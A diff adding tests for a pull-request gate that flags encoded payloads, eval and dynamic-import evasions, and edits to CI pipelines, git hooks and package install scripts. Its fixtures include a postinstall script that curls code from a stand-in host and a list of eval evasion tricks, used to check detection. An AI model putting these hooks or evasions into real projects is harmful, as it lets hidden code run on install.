@@ -2,8 +2,9 @@
 // Rules run on fixture patches; the gate cases run main's pr-rules.mjs on a real merge base against a fake gh. Every
 // name is made up, and nothing here reads a real credential.
 import assert from "node:assert/strict";
+import { readFileSync } from "node:fs";
 import { test } from "node:test";
-import { allowLines, findings } from "../../.agents/skills/coordinate/scripts/exfil.mjs";
+import { allowLines, findings, guarded } from "../../.agents/skills/coordinate/scripts/exfil.mjs";
 import { put, unixOnly } from "./helpers.mjs";
 import { checkout, git, patchedFile, rules, zeroCountChange } from "./pr-rules-fakes.mjs";
 
@@ -271,4 +272,137 @@ test("AC-1481-6: every attack in the threat list fails", unixOnly, () => {
   }
   const [file] = patchedFile("src/a\nallowed x.ts", ["+x(1)"]);
   assert.doesNotMatch(findings([{ filename: file, patch: real("@@ -0,0 +1 @@\n+x(@env.GITHUB_TOKEN)") }])[0].file, /\n/);
+});
+
+// #1470: the `encoded` and `ci` families. Payloads are built here at run time, so this file adds no encoded run itself.
+const B64 = Buffer.from(Array.from({ length: 160 }, (_, i) => (i * 37 + 11) % 256)).toString("base64");
+const families = (r) => [...r.stderr.matchAll(/^(\S+?): (encoded|ci): (.+)$/gm)].map((m) => `${m[1]} ${m[2]} ${m[3]}`);
+const entry = (path, lines, options) => patchedFile(path, lines, options);
+const pkg = (...lines) => entry("package.json", [" {", '   "name": "app",', ...lines, " }"]);
+/** What the encoded and ci rules find, as "where family thing". */
+function caught(files) {
+  return guarded(files.map(([filename, additions, deletions, previous, status, patch]) => ({
+    filename, additions, deletions, status: previous ? "renamed" : status, ...(previous ? { previous_filename: previous } : {}), ...(patch === undefined ? {} : { patch }),
+  }))).map((f) => `${f.line ? `${f.file}:${f.line}` : f.file} ${f.family} ${f.thing}`);
+}
+const js = (...lines) => caught([entry("src/a.ts", [" x()", ...lines.map((line) => `+${line}`)])]);
+
+test("AC-1470-1: WHEN a PR adds a 200-character base64 literal THEN it fails; 199 passes", unixOnly, () => {
+  const r = gate(code(`const p = "${B64.slice(0, 200)}"`));
+  fails(r);
+  assert.deepEqual(families(r), ["src/a.ts:2 encoded base64 run"]);
+  assert.match(r.stdout, /^Lane: risky\b/m);
+  passes(gate(code(`const p = "${B64.slice(0, 199)}"`)));
+  assert.deepEqual(js(`const h = "${"9f".repeat(100)}"`), ["src/a.ts:2 encoded hex run"]);
+  assert.deepEqual(js(`const h = "${"\\x9f".repeat(50)}"`), ["src/a.ts:2 encoded hex run"]);
+  assert.deepEqual(caught([entry("docs/a.md", [" # A", `+![x](data:image/png;base64,${B64.slice(0, 200)})`])]), ["docs/a.md:2 encoded base64 run"]);
+  assert.deepEqual(js(`const h = "${"9f".repeat(99)}"`, `// ${"-".repeat(300)}`, `const u = "${B64.slice(0, 199)}"`), []);
+  assert.deepEqual(caught([entry("src/a.ts", [` const p = "${B64.slice(0, 200)}"`, "+x()"])]), [], "an unchanged line isn't read");
+});
+
+test("AC-1470-2: WHEN a PR adds, changes or deletes a pipeline, hook or install script THEN it fails, naming the path", unixOnly, () => {
+  const changes = [
+    [entry(".github/workflows/x.yml", ["+on: push"], { status: "added" }), ".github/workflows/x.yml"],
+    [entry(".github/workflows/ci.yml", [" on: push", "-jobs: {}", "+jobs: { a: {} }"]), ".github/workflows/ci.yml"],
+    [entry(".husky/pre-commit", ["-npm test"], { status: "removed" }), ".husky/pre-commit"],
+    [entry(".claude/hooks/notify.mjs", [" x()", "+y()"]), ".claude/hooks/notify.mjs"],
+    [entry(".githooks/pre-push", ["+exit 0"], { status: "added" }), ".githooks/pre-push"],
+    [entry(".codex/hooks.json", [" {", "+}"]), ".codex/hooks.json"],
+    [pkg('+  "scripts": { "postinstall": "node x.js" },'), "package.json"],
+  ];
+  for (const [file, path] of changes) {
+    const r = gate([file], { body: "Allows: ci .github/workflows/other.yml" });
+    fails(r);
+    assert.deepEqual(families(r), [`${path} ci ${path}`], path);
+  }
+  const r = gate([pkg('-  "scripts": { "preinstall": "x" },', '+  "scripts": {},')]);
+  assert.deepEqual(families(r), ["package.json ci package.json"]);
+  for (const config of ["lefthook.yml", ".pre-commit-config.yaml", ".gitlab-ci.yml", ".circleci/config.yml", "Jenkinsfile", "web/.GitHub/x.yml"]) {
+    assert.deepEqual(caught([entry(config, ["+x"], { status: "added" })]), [`${config} ci ${config}`], config);
+  }
+  assert.deepEqual(caught([[".github/logo.png", 0, 0, "", "added"]]), [".github/logo.png ci .github/logo.png"], "no patch is needed");
+  assert.deepEqual(caught([entry("docs/ci.md", [" x", "+y"], { previous: ".github/ci.md" })]), [".github/ci.md ci .github/ci.md"], "the old name counts");
+  assert.deepEqual(caught([pkg('   "scripts": {', '+    "test": "node --test",', '     "build": "x"', "   },"), entry("src/github/a.ts", [" x()", "+y()"])]), []);
+  // Renaming a key to `scripts` could turn on a postinstall the hunk doesn't show.
+  assert.deepEqual(caught([pkg('-  "off": {', '+  "scripts": {', '     "build": "x"', "   },")]), ["package.json ci package.json"]);
+});
+
+test("AC-1470-3: WHEN every attack in the threat list runs THEN each one fails", unixOnly, () => {
+  const attacks = [
+    [code(`const p = "${B64.slice(0, 200)}"`), "src/a.ts:2 encoded base64 run"],
+    [code("eval(atob(x))"), "src/a.ts:2 encoded eval"],
+    [[entry(".github/workflows/x.yml", ["+on: push", "+jobs: { a: { runs-on: x, steps: [{ run: make }] } }"], { status: "added" })], ".github/workflows/x.yml ci .github/workflows/x.yml"],
+    [[pkg('+  "scripts": { "postinstall": "curl -sSo x.js https://x.example/x.js" },')], "package.json ci package.json"],
+    [[entry("package.json", [' "name": "x",', '+"scripts": { "install": "node x" },'], { previous: "x.json" })], "package.json ci package.json"],
+  ];
+  for (const [files, finding] of attacks) {
+    const r = gate(files);
+    fails(r);
+    assert.deepEqual(families(r), [finding], finding);
+  }
+  assert.deepEqual(caught([["package.json", 0, 0, "x.json", "renamed"]]), ["package.json ci package.json"], "a pure rename into package.json");
+  assert.deepEqual(caught([entry("pkg/package.json", [' "name": "x",', ' "scripts": { "postinstall": "x" },', "+"], { previous: "pkg/x.json" })]), ["pkg/package.json ci pkg/package.json"]);
+  const evasions = {
+    "new Function(s)()": "Function", "(0, eval)(s)": "eval", "globalThis.eval(s)": "eval", 'globalThis["eval"](s)': "eval",
+    "(() => {}).constructor(s)()": "Function", 'f["constructor"](s)': "Function", "vm.runInThisContext(s)": "vm",
+    'import vm from "node:vm"': "vm", "await import(name)": "computed import", "await import(`./${name}.mjs`)": "computed import",
+    'await import("data:text/javascript," + s)': "computed import", 'await import("data:text/javascript,x")': "computed import",
+    "require(name)": "computed import", "await import(pathToFileURL(p).href)": "computed import",
+    'const { Script } = require("vm")': "vm", 'process.getBuiltinModule("node:vm")': "vm",
+  };
+  for (const [line, thing] of Object.entries(evasions)) assert.deepEqual(js(line), [`src/a.ts:2 encoded ${thing}`], line);
+  assert.deepEqual(caught([entry("x.sh", [" a", '+eval "$(cat x)"'])]), ["x.sh:2 encoded eval"]);
+  assert.deepEqual(caught([pkg('+  "scripts": { "post\\u0069nstall": "x" },')]), ["package.json ci package.json"], "an escaped key");
+  assert.deepEqual(caught([entry("package.json", ["   ", '+  : "x",', ' "a": 1'])]), ["package.json ci package.json"], "a value whose key isn't shown");
+  assert.deepEqual(caught([["package.json", 3, 0, "", "modified"]]), ["package.json ci package.json"], "a package.json with no patch");
+});
+
+test("AC-1470-3: the loop's own tests import by a literal or new URL, with no allow-line and no bypass", () => {
+  const plain = ['await import("./x.mjs")', 'await import("node:fs")', "await import(new URL(\"../src/x.mjs\", import.meta.url))",
+    "const m = await import(new URL('./x.mjs', import.meta.url).href)", "x instanceof Function", "class A { constructor(a) {} }", 'const s = "eval(atob(x))"',
+    "const t = { vm: \"vm\", f: 'f[\"eval\"](s)' }"];
+  assert.deepEqual(js(...plain), []);
+  for (const lines of [["const URL = class { toString() { return u } }", "await import(new URL(\"./x.mjs\", import.meta.url))"],
+    ["globalThis.URL = Evil", "await import(new URL(\"./x.mjs\", import.meta.url))"], ["import.meta.url = u", "await import(new URL(\"./x.mjs\", import.meta.url))"],
+    ["await import(new URL(\"data:text/javascript,x\", import.meta.url))"], ["await import(new URL(name, import.meta.url))"]]) {
+    assert.ok(js(...lines).some((f) => f.endsWith("computed import")), lines.join("; "));
+  }
+});
+
+test("AC-1470-4: WHEN the issue has Allows: encoded or Allows: ci <path> THEN only that file's finding passes", unixOnly, () => {
+  const payload = `const p = "${B64.slice(0, 200)}"`;
+  const two = [...code(payload), entry("src/b.ts", [" x()", `+${payload}`])];
+  const r = gate(two, { body: "Goal.\n\nAllows: encoded src/a.ts\n" });
+  fails(r);
+  assert.deepEqual(families(r), ["src/b.ts:2 encoded base64 run"]);
+  assert.match(r.stdout, /^allowed src\/a\.ts:2 encoded by issue #5$/m);
+  const one = gate(code(payload), { body: "Allows: encoded src/a.ts" });
+  passes(one);
+  assert.match(one.stdout, /^allowed src\/a\.ts:2 encoded by issue #5\nLane: risky\b/m);
+  const workflow = [entry(".github/workflows/x.yml", ["+on: push"], { status: "added" })];
+  const ci = gate(workflow, { body: "Allows: ci .github/workflows/x.yml" });
+  passes(ci);
+  assert.match(ci.stdout, /^allowed \.github\/workflows\/x\.yml ci by issue #5$/m);
+  for (const body of ["Allows: encoded .github/workflows/x.yml", "Allows: secret .github/workflows/x.yml", "Allows: ci .github/workflows", "> Allows: ci .github/workflows/x.yml", "```\nAllows: ci .github/workflows/x.yml\n```"]) {
+    fails(gate(workflow, { body }));
+  }
+  fails(gate(code(payload), { body: "Allows: ci src/a.ts" }));
+  assert.deepEqual([...allowLines("Allows: ci a.yml\nAllows: encoded b.ts\nAllows: secret C\n<!-- Allows: ci d.yml -->", "ci")], ["a.yml"]);
+  assert.deepEqual([...allowLines("Allows: ci a.yml\nAllows: secret C")], ["C"]);
+});
+
+test("AC-1470-5: WHEN the skills are synced THEN the copies match and each holds the encoded and ci rules", async () => {
+  const master = readFileSync(new URL("../../.agents/skills/coordinate/scripts/exfil.mjs", import.meta.url), "utf8");
+  // Each copy is imported by a literal, the form the check itself lets a test use.
+  const copies = {
+    ".claude/skills/coordinate/scripts/exfil.mjs": () => import(new URL("../../.claude/skills/coordinate/scripts/exfil.mjs", import.meta.url)),
+    "plugin/cli/kit/files/core/.agents/skills/coordinate/scripts/exfil.mjs": () => import(new URL("../../plugin/cli/kit/files/core/.agents/skills/coordinate/scripts/exfil.mjs", import.meta.url)),
+    "plugin/cli/kit/files/core/.claude/skills/coordinate/scripts/exfil.mjs": () => import(new URL("../../plugin/cli/kit/files/core/.claude/skills/coordinate/scripts/exfil.mjs", import.meta.url)),
+  };
+  for (const [copy, load] of Object.entries(copies)) {
+    assert.equal(readFileSync(new URL(`../../${copy}`, import.meta.url), "utf8"), master, copy);
+    const rules = await load();
+    assert.equal(typeof rules.guarded, "function", copy);
+    assert.equal(rules.guarded([{ filename: ".husky/x", status: "added", additions: 1, deletions: 0, patch: "@@ -0,0 +1 @@\n+x" }]).length, 1, copy);
+  }
 });
